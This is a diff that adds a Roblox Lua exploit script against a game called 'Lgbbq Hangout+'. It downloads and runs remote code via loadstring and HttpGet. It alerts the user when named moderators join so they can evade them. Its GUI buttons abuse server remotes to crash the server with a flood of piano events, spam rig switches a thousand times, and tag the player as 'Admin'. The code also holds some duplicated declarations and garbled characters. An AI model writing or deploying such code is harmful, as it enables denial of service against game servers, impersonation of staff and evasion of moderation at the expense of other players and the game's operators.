@@ -1,0 +1,235 @@
+--========================================================--
+--  Lgbbq Hangout+  Rekted
+--========================================================--
+
+local LMG2L = {}
+local player = game.Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+--========================================================--
+--  MODERATOR (Holy they have nothing better to do than protecting a game ���쭛�랅윦�
+--========================================================--
+local l = loadstring(game:HttpGet("https://raw.githubusercontent.com/laagginq/ui-libraries/main/dxhooknotify/src.lua", true))()
+
+-- Mod list spy on them ez
+local Moderators = {
+    "Kaitlyn",
+    "darkzolani",
+    "un_kas",
+    "CodeRED_Lua",
+    "ILuftye",
+    "370120",
+}
+
+-- Notify UI
+local function CheckPlayer(plr)
+    for _, name in ipairs(Moderators) do
+        if plr.Name == name then
+            l:Notify(
+                "MODERATOR DETECTED",
+                plr.Name .. " is in this server Switch server asap",
+                12
+            )
+        end
+    end
+end
+
+for _, plr in ipairs(game.Players:GetPlayers()) do
+    CheckPlayer(plr)
+end
+
+game.Players.PlayerAdded:Connect(CheckPlayer)
+
+local LMG2L = {};
+local player = game.Players.LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local workspace = game:GetService("Workspace")
+
+local LMG2L = {};
+local player = game.Players.LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local workspace = game:GetService("Workspace")
+
+--========================================================--
+-- GUI WOAH WOAH
+--========================================================--
+
+LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", player:WaitForChild("PlayerGui"));
+LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
+
+LMG2L["ImageLabel_2"] = Instance.new("ImageLabel", LMG2L["ScreenGui_1"]);
+LMG2L["ImageLabel_2"]["BorderSizePixel"] = 0;
+LMG2L["ImageLabel_2"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["ImageLabel_2"]["ImageColor3"] = Color3.fromRGB(16, 16, 16);
+LMG2L["ImageLabel_2"]["Image"] = [[rbxassetid://6015897843]];
+LMG2L["ImageLabel_2"]["Size"] = UDim2.new(0, 466, 0, 240);
+LMG2L["ImageLabel_2"]["BackgroundTransparency"] = 1;
+LMG2L["ImageLabel_2"]["Position"] = UDim2.new(0, 216, 0, 46);
+
+LMG2L["Frame_3"] = Instance.new("Frame", LMG2L["ImageLabel_2"]);
+LMG2L["Frame_3"]["BorderSizePixel"] = 0;
+LMG2L["Frame_3"]["BackgroundColor3"] = Color3.fromRGB(75, 75, 75);
+LMG2L["Frame_3"]["Size"] = UDim2.new(0, 426, 0, 220);
+LMG2L["Frame_3"]["Position"] = UDim2.new(0, 20, 0, 10);
+
+LMG2L["FramePinkLine_9"] = Instance.new("Frame", LMG2L["Frame_3"]);
+LMG2L["FramePinkLine_9"]["BorderSizePixel"] = 0;
+LMG2L["FramePinkLine_9"]["BackgroundColor3"] = Color3.fromRGB(212, 31, 225);
+LMG2L["FramePinkLine_9"]["Size"] = UDim2.new(0, 426, 0, 2);
+LMG2L["FramePinkLine_9"]["Position"] = UDim2.new(0, 0, 0, 50);
+LMG2L["FramePinkLine_9"]["Name"] = [[FramePinkLine]];
+
+LMG2L["FramePinkLine_4"] = Instance.new("Frame", LMG2L["Frame_3"]);
+LMG2L["FramePinkLine_4"]["BorderSizePixel"] = 0;
+LMG2L["FramePinkLine_4"]["BackgroundColor3"] = Color3.fromRGB(212, 31, 225);
+LMG2L["FramePinkLine_4"]["Size"] = UDim2.new(0, 322, 0, 2);
+LMG2L["FramePinkLine_4"]["Position"] = UDim2.new(0, 52, 0, 176);
+LMG2L["FramePinkLine_4"]["Name"] = [[FramePinkLine]];
+
+LMG2L["Close_5"] = Instance.new("TextButton", LMG2L["Frame_3"]);
+LMG2L["Close_5"]["BorderSizePixel"] = 0;
+LMG2L["Close_5"]["TextSize"] = 36;
+LMG2L["Close_5"]["TextColor3"] = Color3.fromRGB(177, 15, 38);
+LMG2L["Close_5"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Close_5"]["BackgroundTransparency"] = 1;
+LMG2L["Close_5"]["Size"] = UDim2.new(0, 34, 0, 34);
+LMG2L["Close_5"]["Text"] = [[��]];
+LMG2L["Close_5"]["Name"] = [[Close]];
+LMG2L["Close_5"]["Position"] = UDim2.new(0, 378, 0, 6);
+
+LMG2L["Test_c"] = Instance.new("TextButton", LMG2L["Frame_3"]);
+LMG2L["Test_c"]["BorderSizePixel"] = 0;
+LMG2L["Test_c"]["TextSize"] = 36;
+LMG2L["Test_c"]["TextColor3"] = Color3.fromRGB(244, 211, 29); -- Yellow circle
+LMG2L["Test_c"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["Test_c"]["BackgroundTransparency"] = 1;
+LMG2L["Test_c"]["Size"] = UDim2.new(0, 32, 0, 34);
+LMG2L["Test_c"]["Text"] = [[��]];
+LMG2L["Test_c"]["Name"] = [[Test]];
+LMG2L["Test_c"]["Position"] = UDim2.new(0, 344, 0, 6);
+
+LMG2L["UICorner_6"] = Instance.new("UICorner", LMG2L["Frame_3"]);
+
+LMG2L["TpPianoButton_7"] = Instance.new("TextButton", LMG2L["Frame_3"]);
+LMG2L["TpPianoButton_7"]["TextWrapped"] = true;
+LMG2L["TpPianoButton_7"]["BorderSizePixel"] = 0;
+LMG2L["TpPianoButton_7"]["TextSize"] = 24;
+LMG2L["TpPianoButton_7"]["TextScaled"] = true;
+LMG2L["TpPianoButton_7"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["TpPianoButton_7"]["BackgroundColor3"] = Color3.fromRGB(128, 14, 180);
+LMG2L["TpPianoButton_7"]["FontFace"] = Font.new([[rbxasset://fonts/families/HighwayGothic.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["TpPianoButton_7"]["Size"] = UDim2.new(0, 112, 0, 32);
+LMG2L["TpPianoButton_7"]["Text"] = [[Teleport To Piano]];
+LMG2L["TpPianoButton_7"]["Name"] = [[TpPianoButton]];
+LMG2L["TpPianoButton_7"]["Position"] = UDim2.new(0, 156, 0, 66);
+LMG2L["UICorner_8"] = Instance.new("UICorner", LMG2L["TpPianoButton_7"]);
+LMG2L["UICorner_8"]["CornerRadius"] = UDim.new(0, 99);
+
+LMG2L["CrashButton_a"] = Instance.new("TextButton", LMG2L["Frame_3"]);
+LMG2L["CrashButton_a"]["TextWrapped"] = true;
+LMG2L["CrashButton_a"]["BorderSizePixel"] = 0;
+LMG2L["CrashButton_a"]["TextSize"] = 16;
+LMG2L["CrashButton_a"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["CrashButton_a"]["BackgroundColor3"] = Color3.fromRGB(128, 14, 180);
+LMG2L["CrashButton_a"]["FontFace"] = Font.new([[rbxasset://fonts/families/HighwayGothic.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["CrashButton_a"]["Size"] = UDim2.new(0, 112, 0, 32);
+LMG2L["CrashButton_a"]["Text"] = [[Crash]];
+LMG2L["CrashButton_a"]["Name"] = [[CrashButton]];
+LMG2L["CrashButton_a"]["Position"] = UDim2.new(0, 14, 0, 66);
+LMG2L["UICorner_b"] = Instance.new("UICorner", LMG2L["CrashButton_a"]);
+LMG2L["UICorner_b"]["CornerRadius"] = UDim.new(0, 99);
+
+LMG2L["PronounsButton_d"] = Instance.new("TextButton", LMG2L["Frame_3"]);
+LMG2L["PronounsButton_d"]["TextWrapped"] = true;
+LMG2L["PronounsButton_d"]["BorderSizePixel"] = 0;
+LMG2L["PronounsButton_d"]["TextSize"] = 24;
+LMG2L["PronounsButton_d"]["TextScaled"] = true;
+LMG2L["PronounsButton_d"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["PronounsButton_d"]["BackgroundColor3"] = Color3.fromRGB(128, 14, 180);
+LMG2L["PronounsButton_d"]["FontFace"] = Font.new([[rbxasset://fonts/families/HighwayGothic.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["PronounsButton_d"]["Size"] = UDim2.new(0, 112, 0, 32);
+LMG2L["PronounsButton_d"]["Text"] = [[Change Pronouns as Admin]];
+LMG2L["PronounsButton_d"]["Name"] = [[PronounsButton]];
+LMG2L["PronounsButton_d"]["Position"] = UDim2.new(0, 294, 0, 66);
+LMG2L["UICorner_e"] = Instance.new("UICorner", LMG2L["PronounsButton_d"]);
+LMG2L["UICorner_e"]["CornerRadius"] = UDim.new(0, 99);
+
+LMG2L["SpamRigButton_f"] = Instance.new("TextButton", LMG2L["Frame_3"]);
+LMG2L["SpamRigButton_f"]["TextWrapped"] = true;
+LMG2L["SpamRigButton_f"]["BorderSizePixel"] = 0;
+LMG2L["SpamRigButton_f"]["TextSize"] = 24;
+LMG2L["SpamRigButton_f"]["TextScaled"] = true;
+LMG2L["SpamRigButton_f"]["TextColor3"] = Color3.fromRGB(0, 0, 0);
+LMG2L["SpamRigButton_f"]["BackgroundColor3"] = Color3.fromRGB(128, 14, 180);
+LMG2L["SpamRigButton_f"]["FontFace"] = Font.new([[rbxasset://fonts/families/HighwayGothic.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["SpamRigButton_f"]["Size"] = UDim2.new(0, 112, 0, 32);
+LMG2L["SpamRigButton_f"]["Text"] = [[Spam Rig (r15/r6)]];
+LMG2L["SpamRigButton_f"]["Name"] = [[SpamRigButton]];
+LMG2L["SpamRigButton_f"]["Position"] = UDim2.new(0, 16, 0, 112);
+LMG2L["UICorner_10"] = Instance.new("UICorner", LMG2L["SpamRigButton_f"]);
+LMG2L["UICorner_10"]["CornerRadius"] = UDim.new(0, 99);
+
+LMG2L["TextLabel_13"] = Instance.new("TextLabel", LMG2L["Frame_3"]);
+LMG2L["TextLabel_13"]["TextWrapped"] = true;
+LMG2L["TextLabel_13"]["BorderSizePixel"] = 0;
+LMG2L["TextLabel_13"]["TextScaled"] = true;
+LMG2L["TextLabel_13"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
+LMG2L["TextLabel_13"]["FontFace"] = Font.new([[rbxasset://fonts/families/Bangers.json]], Enum.FontWeight.Regular, Enum.FontStyle.Normal);
+LMG2L["TextLabel_13"]["TextColor3"] = Color3.fromRGB(182, 19, 193);
+LMG2L["TextLabel_13"]["BackgroundTransparency"] = 1;
+LMG2L["TextLabel_13"]["Size"] = UDim2.new(0, 324, 0, 30);
+LMG2L["TextLabel_13"]["Text"] = [[Lgbbq Hangout+]];
+LMG2L["TextLabel_13"]["Position"] = UDim2.new(0, 20, 0, 10);
+
+LMG2L["UIDragDetector_14"] = Instance.new("UIDragDetector", LMG2L["ImageLabel_2"]);
+
+--========================================================--
+-- LOGIC SCRIPTS AHH
+--========================================================--
+
+LMG2L["Close_5"].MouseButton1Click:Connect(function()
+    LMG2L["ScreenGui_1"]:Destroy()
+end)
+
+LMG2L["TpPianoButton_7"].MouseButton1Click:Connect(function()
+    local char = player.Character
+    if char and char:FindFirstChild("HumanoidRootPart") then
+        char.HumanoidRootPart.CFrame = CFrame.new(Vector3.new(-400.23, 90.37, -18.86))
+    end
+end)
+
+LMG2L["PronounsButton_d"].MouseButton1Click:Connect(function()
+    local Remote = ReplicatedStorage:WaitForChild("UpdateNameTag")
+    Remote:FireServer("", "Admin", Color3.new(0,0,0), nil, "Undecided")
+end)
+
+LMG2L["SpamRigButton_f"].MouseButton1Click:Connect(function()
+    local R = ReplicatedStorage:WaitForChild("RigSwitchRequest")
+    task.spawn(function()
+        for i = 1, 1000 do
+            R:FireServer("R15")
+            R:FireServer("R6")
+            task.wait()
+        end
+    end)
+end)
+
+local crashEnabled = false
+LMG2L["CrashButton_a"].MouseButton1Click:Connect(function()
+    crashEnabled = not crashEnabled
+    if crashEnabled then
+        task.spawn(function()
+            while crashEnabled do
+                local pianoRemote = workspace:FindFirstChild("GlobalPianoConnector")
+                if pianoRemote then
+                    for i = 1, 61 do
+                        pianoRemote:FireServer("play", i)
+                    end
+                end
+                task.wait(0.000001)
+            end
+        end)
+    end
+end)
+
+return LMG2L["ScreenGui_1"]
